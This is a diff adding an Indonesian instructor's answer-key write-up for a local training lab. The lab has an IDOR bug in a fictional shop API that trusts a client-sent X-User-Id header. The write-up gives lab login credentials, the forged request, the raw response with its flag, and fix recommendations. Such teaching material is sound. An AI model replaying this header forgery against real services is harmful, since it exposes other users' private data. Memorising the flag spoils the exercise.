@@ -1,0 +1,77 @@
+================================================================================
+POC LAB 3 — MANIPULASI REQUEST API (HEADER TRUST IDOR)
+================================================================================
+Tingkat Kesulitan : Menengah
+Poin Dasar        : 300 Poin
+Target Endpoint   : GET /api/v1/orders
+Header Kunci      : X-User-Id: <id>
+Tipe Kerentanan   : Insecure Direct Object Reference (Header Manipulation)
+Status Akses      : DOKUMEN INTERNAL INSTRUKTUR / GURU (OFFLINE ONLY)
+================================================================================
+
+[1. PENJELASAN KERENTANAN]
+Backend API NusaMart dirancang untuk melayani aplikasi frontend/mobile. Namun,
+developer membuat kesalahan arsitektur: API mempercayai header HTTP yang dikirim
+oleh klien (`X-User-Id`) untuk menentukan data pesanan siapa yang harus dikembalikan,
+alih-alih membaca data session dari server.
+
+Jika header `X-User-Id` tidak dikirim, API merespons:
+400 Bad Request {"error": "missing_header", "message": "Header X-User-Id wajib disertakan"}
+
+Jika header `X-User-Id` diganti menjadi ID pengguna lain, server tanpa curiga
+mengembalikan seluruh riwayat pesanan pengguna tersebut, termasuk catatan rahasia
+(gift note) yang mengandung data sensitif / flag.
+
+[2. LANGKAH-LANGKAH EKSPLOITASI (POC)]
+1. Buka Mini Repeater (http://127.0.0.1:8081). Pastikan terhubung ke target :9000.
+2. Login di NusaMart sebagai `budi / nusa2026` agar session cookie terbentuk.
+3. Di Mini Repeater, buka tab 'Repeater'.
+4. Siapkan HTTP Request:
+   Method : GET
+   Path   : /api/v1/orders
+   Header :
+     Host: 127.0.0.1:9000
+     Cookie: session=<salin_session_budi_dari_tab_history>
+     X-User-Id: 6
+5. Klik tombol 'Send' untuk mengirim request.
+6. Periksa respons JSON yang diterima.
+7. Pada objek pesanan ID #1006 milik Dewi (user_id 6), temukan field:
+   "gift_note": "Catatan pengiriman VIP: FLAG{header_user_id_dipercaya}"
+
+[3. RAW HTTP REQUEST & RESPONSE]
+--- REQUEST ---
+GET /api/v1/orders HTTP/1.1
+Host: 127.0.0.1:9000
+User-Agent: MiniRepeater/2.0
+Cookie: session=eyJ1c2VyIjoiYnVkaSJ9...
+X-User-Id: 6
+
+--- RESPONSE (HTTP/1.1 200 OK) ---
+Content-Type: application/json
+
+[
+  {
+    "id": 1006,
+    "user_id": 6,
+    "total": 3500000,
+    "status": "diproses",
+    "catatan_gudang": "Prioritas kirim instan kurir",
+    "gift_note": "Catatan pengiriman VIP: FLAG{header_user_id_dipercaya}",
+    "created_at": "2026-11-20 14:10:00"
+  }
+]
+
+[4. FLAG & VERIFIKASI]
+Flag : FLAG{header_user_id_dipercaya}
+Submit di : Portal Peserta (port 5000) -> Menu Akun / Submit Flag -> LAB 3
+
+[5. REKOMENDASI PERBAIKAN (MITIGASI)]
+- Jangan pernah mempercayai header identitas (seperti X-User-Id, X-Account-Id)
+  yang dikirim langsung dari browser/klien.
+- Ambil identitas pengguna secara eksklusif dari token JWT atau session server
+  yang telah terverifikasi secara kriptografis:
+  current_user_id = verify_jwt_or_session(request)
+- Jika menggunakan API Gateway yang meneruskan header identitas ke microservice internal,
+  pastikan gateway tersebut membuang (strip) semua header X-User-Id dari klien eksternal
+  sebelum membubuhkan identitas asli yang terautentikasi.
+================================================================================
